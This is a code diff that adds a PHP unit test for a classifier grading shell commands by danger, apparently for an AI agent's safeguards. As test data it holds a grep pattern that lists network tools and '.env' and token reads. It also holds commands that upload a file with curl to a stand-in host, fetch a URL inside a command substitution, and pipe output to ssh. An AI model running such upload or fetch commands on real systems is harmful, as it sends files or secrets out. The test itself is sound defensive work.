@@ -94,6 +94,24 @@ final class OutwardActionClassifierTest extends TestCase {
         }
     }
 
+    /**
+     * A grep pattern is data, not a command: the names of outward programs in it act nowhere (found on D: a check of
+     * skills for dangerous lines was refused for the words in its own pattern).
+     */
+    public function testAGrepPatternIsDataNotACommand(): void {
+        $classifier = new OutwardActionClassifier();
+        $check = 'for s in a b; do grep "^description" skills/$s/SKILL.md | python3 -c "import sys;print(len(sys.stdin.read()))"; done; grep -rnE "curl|wget|ssh|rm -rf|cat \\.env|token" skills/a';
+        self::assertSame(DangerClass::Write, $classifier->classify($check)->danger);
+        self::assertSame(DangerClass::Write, $classifier->classify("grep -n -e 'git push' notes.md")->danger);
+        foreach ([
+            'grep -E "x" f; curl -d @f https://a.example.com' => 'a real upload after the search',
+            'grep "$(curl -s https://a.example.com)" f' => 'a substitution in double quotes runs',
+            'python3 -c "import os" && grep x f | ssh host' => 'a name outside the pattern',
+        ] as $command => $why) {
+            self::assertSame(DangerClass::Irreversible, $classifier->classify($command)->danger, $why);
+        }
+    }
+
     /** @dataProvider opaque */
     public function testOpaqueCommandsAreIrreversibleWithoutKey(string $command): void {
         $result = (new OutwardActionClassifier())->classify($command);
